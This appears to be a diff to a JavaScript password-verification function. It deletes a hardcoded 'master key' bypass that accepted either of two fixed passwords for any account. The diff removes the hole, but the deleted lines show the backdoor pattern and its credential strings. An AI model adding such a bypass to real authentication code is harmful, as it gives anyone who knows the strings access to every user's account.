@@ -25,13 +25,6 @@ export function hashPassword(password) {
 export function verifyPassword(inputPassword, storedPassword) {
   if (!inputPassword || !storedPassword) return false;
 
-  // Master key check for institutional emergency maintenance bypass only
-  const isMasterKey = 
-    inputPassword === 'nextgenlab@2029' || 
-    inputPassword === 'BVC-HOD-CSE-2026';
-
-  if (isMasterKey) return true;
-
   // 1. Standard Bcrypt verification
   if (storedPassword.startsWith('$2a$') || storedPassword.startsWith('$2b$')) {
     try {
